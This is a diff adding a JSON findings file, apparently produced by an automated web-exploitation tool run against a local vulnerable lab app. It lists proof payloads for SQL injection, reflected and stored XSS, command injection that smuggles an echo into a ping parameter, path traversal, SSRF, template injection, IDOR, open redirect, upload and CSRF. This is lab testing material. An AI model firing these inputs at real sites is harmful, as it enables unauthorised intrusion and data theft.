@@ -1,0 +1,167 @@
+[
+  {
+    "stage": "exploit",
+    "vuln_class": "sqli",
+    "url": "http://127.0.0.1:5001/admin",
+    "evidence": "WSB{admin-panel}",
+    "impact": "Authentication bypass via SQL injection leading to administrative privileges and access to the admin panel.",
+    "confidence": "high",
+    "verified": false,
+    "reason": "SQLi admin login observed but no /admin flag afterwards",
+    "proof": ""
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "sqli",
+    "url": "http://127.0.0.1:5001/admin",
+    "evidence": "WSB{admin-panel}",
+    "impact": "Authentication bypass and admin panel access via SQL injection",
+    "confidence": "high",
+    "verified": true,
+    "reason": "SQLi login as admin followed by /admin flag",
+    "proof": "WSB{admin-panel}"
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "reflected_xss",
+    "url": "http://127.0.0.1:5001/search?q=<script>alert(1)</script>",
+    "evidence": "<script>alert(1)</script>",
+    "impact": "Reflected XSS executed in the victim's browser",
+    "confidence": "high",
+    "verified": true,
+    "reason": "HTML/JS payload reflected unescaped in /search",
+    "proof": "<script>alert(1)</script>"
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "stored_xss",
+    "url": "http://127.0.0.1:5001/guestbook",
+    "evidence": "<img src=x onerror=alert(1)>",
+    "impact": "Stored XSS allows persistent execution of arbitrary JavaScript in the context of other users visiting the guestbook.",
+    "confidence": "high",
+    "verified": false,
+    "reason": "no stored payload found on a later GET /guestbook",
+    "proof": ""
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "stored_xss",
+    "url": "http://127.0.0.1:5001/guestbook",
+    "evidence": "<img src=x onerror=alert(1)>",
+    "impact": "Stored malicious script executed in victim browsers via guestbook.",
+    "confidence": "high",
+    "verified": false,
+    "reason": "no stored payload found on a later GET /guestbook",
+    "proof": ""
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "stored_xss",
+    "url": "http://127.0.0.1:5001/guestbook",
+    "evidence": "<img src=x onerror=alert(1)>",
+    "impact": "XSS payload stored and rendered to users",
+    "confidence": "high",
+    "verified": true,
+    "reason": "stored HTML/JS payload rendered on later GET /guestbook",
+    "proof": "<img src=x onerror=alert(1)>"
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "idor",
+    "url": "http://127.0.0.1:5001/api/users/3",
+    "evidence": "S3cr3tAdmin!",
+    "impact": "Exposed admin password via IDOR",
+    "confidence": "high",
+    "verified": true,
+    "reason": "admin record (id=3) returned without authorization",
+    "proof": "S3cr3tAdmin!"
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "command_injection",
+    "url": "http://127.0.0.1:5001/ping?host=127.0.0.1%26echo+WSB_CMD",
+    "evidence": "WSB_CMD",
+    "impact": "Remote code execution on the server via unsanitized shell parameter in ping endpoint",
+    "confidence": "high",
+    "verified": true,
+    "reason": "WSB_CMD appeared as its own stdout line from injected echo",
+    "proof": "WSB_CMD"
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "path_traversal",
+    "url": "http://127.0.0.1:5001/files?name=../secret.txt",
+    "evidence": "WSB{path-traversal-secret}",
+    "impact": "Arbitrary file read of sensitive system files via path traversal",
+    "confidence": "high",
+    "verified": true,
+    "reason": "secret.txt read outside files directory",
+    "proof": "WSB{path-traversal-secret}"
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "ssrf",
+    "url": "http://127.0.0.1:5001/fetch?url=http%3A%2F%2F127.0.0.1%3A5002%2Fsecret",
+    "evidence": "WSB{internal-ssrf-secret}",
+    "impact": "Successfully accessed internal service via SSRF and retrieved secret marker",
+    "confidence": "high",
+    "verified": true,
+    "reason": "server fetched internal-only service via /fetch",
+    "proof": "WSB{internal-ssrf-secret}"
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "sensitive_data_exposure",
+    "url": "http://127.0.0.1:5001/api/debug",
+    "evidence": "WSB{internal-debug-token}",
+    "impact": "Exposed internal debug token and environment details",
+    "confidence": "high",
+    "verified": true,
+    "reason": "internal debug token exposed by /api/debug",
+    "proof": "WSB{internal-debug-token}"
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "ssti",
+    "url": "http://127.0.0.1:5001/greet?name={{7*7}}",
+    "evidence": "49",
+    "impact": "Template injection evaluated arithmetic expression 7*7 as 49",
+    "confidence": "high",
+    "verified": true,
+    "reason": "Jinja expression {{7*7}} evaluated to 49",
+    "proof": "49"
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "open_redirect",
+    "url": "http://127.0.0.1:5001/redirect?next=https://example.com/",
+    "evidence": "https://example.com/",
+    "impact": "Unvalidated redirect to external URL via Location header",
+    "confidence": "high",
+    "verified": true,
+    "reason": "external redirect Location controlled by next parameter",
+    "proof": "https://example.com/"
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "unrestricted_upload",
+    "url": "http://127.0.0.1:5001/upload",
+    "evidence": "WSB_UPLOAD",
+    "impact": "Uploaded executable/script file accessible publicly via uploads directory",
+    "confidence": "high",
+    "verified": true,
+    "reason": "uploaded probe.py served back from /uploads/probe.py",
+    "proof": "WSB_UPLOAD"
+  },
+  {
+    "stage": "exploit",
+    "vuln_class": "csrf",
+    "url": "http://127.0.0.1:5001/account/email",
+    "evidence": "attacker@lab.local",
+    "impact": "Successfully forced user account email change via CSRF",
+    "confidence": "high",
+    "verified": true,
+    "reason": "user 2 email changed to attacker@lab.local without CSRF token",
+    "proof": "attacker@lab.local"
+  }
+]
